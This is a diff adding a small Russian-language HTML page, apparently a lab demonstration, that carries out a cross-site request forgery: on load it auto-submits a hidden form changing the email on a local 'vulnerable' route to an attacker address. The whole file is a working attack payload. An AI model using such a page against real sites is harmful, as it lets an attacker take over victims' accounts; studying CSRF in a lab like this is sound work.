@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8" />
+  <title>CSRF Attack</title>
+</head>
+<body>
+  <h1>Вредоносная страница</h1>
+  <p>Эта страница автоматически отправляет POST-запрос на уязвимый маршрут.</p>
+
+  <form id="attackForm" action="http://localhost:3000/vulnerable/update-email" method="POST">
+    <input type="hidden" name="email" value="hacker@evil.com" />
+  </form>
+
+  <script>
+    document.getElementById('attackForm').submit();
+  </script>
+</body>
+</html>
